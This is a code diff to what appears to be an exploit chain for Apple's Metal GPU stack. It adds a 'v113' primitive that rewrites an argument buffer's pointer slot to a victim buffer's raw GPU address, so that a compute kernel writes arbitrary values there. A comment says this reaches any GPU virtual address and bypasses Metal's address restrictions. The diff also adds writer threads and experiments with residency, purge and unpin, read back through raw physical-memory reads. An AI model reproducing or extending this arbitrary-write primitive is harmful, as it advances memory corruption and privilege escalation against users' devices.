@@ -7461,6 +7461,42 @@ static void *V110WriterThread(void *arg)
     return NULL;
 }
 
+
+// ---- v113: argument-buffer pointer-slot GPU writer ------------------------
+// The encoded .pointer slot in an argument buffer is a raw GPU VA; a compute
+// kernel storing through it writes to ANY GPU VA via the normal GMMU path
+// (no MTL4 setAddress arena restriction, no Metal retain of the target).
+static volatile int g_v113run = 0;
+static volatile long g_v113cnt = 0;
+static id<MTLDevice> g_v113dev;
+static id<MTLCommandQueue> g_v113q;
+static id<MTLComputePipelineState> g_v113pso;
+static id<MTLBuffer> g_v113arg;
+static int g_v113off = 0;
+static uint64_t g_v113gva = 0;
+static void *V113WriterThread(void *arg)
+{
+    (void)arg;
+    @autoreleasepool {
+        while (g_v113run) {
+            @autoreleasepool {
+                if (!g_v113arg || !g_v113pso || !g_v113q) break;
+                id<MTLCommandBuffer> cb = [g_v113q commandBuffer];
+                id<MTLComputeCommandEncoder> en = [cb computeCommandEncoder];
+                [en setComputePipelineState:g_v113pso];
+                [en setBuffer:g_v113arg offset:0 atIndex:0];
+                [en useResource:g_v113arg usage:MTLResourceUsageRead];
+                [en dispatchThreads:MTLSizeMake(2048,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                [en endEncoding];
+                [cb commit];
+                g_v113cnt++;
+                usleep(100);
+            }
+        }
+    }
+    return NULL;
+}
+
 static void Stage3Unpin32Entry(void)
 {
     int argc = *_NSGetArgc(); char **argv = *_NSGetArgv();
@@ -7962,6 +7998,78 @@ static void Stage3Unpin32Entry(void)
                     PLog(@"F86 v110 writer thread started");
                 }
             }
+            // ---- v113: argbuf pointer-slot writer setup (target = victim GPU VA)
+            static pthread_t v113th;
+            if (getenv("F86V113") != NULL && vics[0]) {
+                g_v113gva = (uint64_t)vics[0].gpuAddress;
+                NSError *e13 = nil;
+                NSString *src13 = @"#include <metal_stdlib>\nusing namespace metal;\n"
+                  "struct Args { device ulong* p; };\n"
+                  "kernel void wr(device Args& a [[buffer(0)]], uint gid [[thread_position_in_grid]]) {\n"
+                  "  a.p[gid] = 0xDEADBEEFCAFEBABEULL;\n"
+                  "}\n";
+                id<MTLLibrary> l13 = [dev newLibraryWithSource:src13 options:nil error:&e13];
+                g_v113pso = l13 ? [dev newComputePipelineStateWithFunction:[l13 newFunctionWithName:@"wr"] error:&e13] : nil;
+                MTLArgumentDescriptor *d13 = [MTLArgumentDescriptor argumentDescriptor];
+                d13.index = 0; d13.dataType = MTLDataTypePointer; d13.access = MTLArgumentAccessReadWrite;
+                id<MTLArgumentEncoder> ae13 = [dev newArgumentEncoderWithArguments:@[d13]];
+                NSUInteger len13 = ae13 ? ae13.encodedLength : 0;
+                g_v113arg = ae13 ? [dev newBufferWithLength:MAX(len13,(NSUInteger)64) options:MTLResourceStorageModeShared] : nil;
+                if (g_v113arg) {
+                    memset(g_v113arg.contents, 0x55, g_v113arg.length);
+                    [ae13 setArgumentBuffer:g_v113arg offset:0];
+                    [ae13 setBuffer:vics[0] offset:0 atIndex:0];
+                    uint8_t *ap13 = (uint8_t *)g_v113arg.contents;
+                    int off13 = -1;
+                    for (NSUInteger q = 0; q*8 < g_v113arg.length; ++q) {
+                        uint64_t v = *(uint64_t *)(ap13 + q*8);
+                        if (v != 0x5555555555555555ULL) { off13 = (int)(q*8); break; }
+                    }
+                    g_v113off = off13;
+                    PLog(@"F86 v113 argbuf len=%lu ptrOff=%d pso=%p gva=%#llx err=%s", (unsigned long)len13, off13, g_v113pso, g_v113gva, e13 ? e13.localizedDescription.UTF8String : "-");
+                    if (off13 >= 0 && g_v113pso) {
+                        // rewrite slot to the victim's raw GPU VA
+                        *(uint64_t *)(ap13 + off13) = g_v113gva;
+                        g_v113q = q;
+                        // positive control: one synchronous write through the slot
+                        memset(vics[0].contents, 0, g_victim_sz);
+                        id<MTLCommandBuffer> cb13 = [q commandBuffer];
+                        id<MTLComputeCommandEncoder> en13 = [cb13 computeCommandEncoder];
+                        [en13 setComputePipelineState:g_v113pso];
+                        [en13 setBuffer:g_v113arg offset:0 atIndex:0];
+                        [en13 useResource:g_v113arg usage:MTLResourceUsageRead];
+                        [en13 useResource:vics[0] usage:MTLResourceUsageWrite];
+                        [en13 dispatchThreads:MTLSizeMake(2048,1,1) threadsPerThreadgroup:MTLSizeMake(64,1,1)];
+                        [en13 endEncoding];
+                        [cb13 commit]; [cb13 waitUntilCompleted];
+                        PLog(@"F86 v113 control cb13 status=%ld slot=%#llx", (long)cb13.status, *(uint64_t *)((uint8_t *)g_v113arg.contents + off13));
+                        if (getenv("F86V116") != NULL) {
+                            // release command buffer/encoder to drop residency, then check wire
+                            @autoreleasepool { en13 = nil; cb13 = nil; }
+                            PLog(@"F86 v116 cb released");
+                        }
+                        int c13 = 0;
+                        for (int i = 0; i < 2048; ++i) if (((uint64_t *)vics[0].contents)[i] == 0xDEADBEEFCAFEBABEULL) c13++;
+                        PLog(@"F86 v113 control argbuf write marker=%d/2048", c13);
+                        g_v113run = 1; g_v113cnt = 0;
+                        pthread_create(&v113th, NULL, V113WriterThread, NULL);
+                        PLog(@"F86 v113 writer thread started");
+                        if (getenv("F86V115") != NULL) {
+                            // stop writer thread before purge to see if unpin works
+                            g_v113run = 0;
+                            pthread_join(v113th, NULL);
+                            PLog(@"F86 v115 writer stopped pre-purge cnt=%ld", g_v113cnt);
+                        }
+                        if (getenv("F86V114") != NULL) {
+                            memset(vics[0].contents, 0, g_victim_sz);
+                            usleep(100000);
+                            int c14 = 0;
+                            for (int i = 0; i < 2048; ++i) if (((uint64_t *)vics[0].contents)[i] == 0xDEADBEEFCAFEBABEULL) c14++;
+                            PLog(@"F86 v114 writer-without-useResource marker=%d/2048", c14);
+                        }
+                    }
+                }
+            }
             if (vics[0]) { g_v111gva = (uint64_t)vics[0].gpuAddress; g_v111cpu = vics[0].contents; }
             NSUInteger ps = 0;
             if ([vics[0] respondsToSelector:@selector(setPurgeableState:)])
@@ -8074,7 +8182,7 @@ static void Stage3Unpin32Entry(void)
                     RawRead(vpa[0] + delta, hc, 64);
                     PLog(@"F29 CONTENT %016llx %016llx %016llx %016llx %016llx %016llx %016llx %016llx",
                          hc[0], hc[1], hc[2], hc[3], hc[4], hc[5], hc[6], hc[7]);
-                    if (getenv("F86V108") != NULL || getenv("F86V109") != NULL || getenv("F86V110") != NULL || getenv("F86V111") != NULL) {
+                    if (getenv("F86V108") != NULL || getenv("F86V109") != NULL || getenv("F86V110") != NULL || getenv("F86V111") != NULL || getenv("F86V113") != NULL) {
                         int mh = 0;
                         for (int i = 0; i < 2048; ++i) {
                             uint64_t v = 0; RawRead(vpa[0] + delta + (uint64_t)i * 8ULL, &v, 8);
@@ -8095,6 +8203,11 @@ static void Stage3Unpin32Entry(void)
                 g_v110run = 0;
                 if (getenv("F86V110") != NULL) pthread_join(v110th, NULL);
                 PLog(@"F86 v110/v111 writer stopped cnt=%ld", g_v110cnt);
+            }
+            if (getenv("F86V113") != NULL) {
+                g_v113run = 0;
+                pthread_join(v113th, NULL);
+                PLog(@"F86 v113 writer stopped cnt=%ld", g_v113cnt);
             }
             FTE29("keep");
             uint64_t kc[8]; memset(kc, 0, sizeof kc);
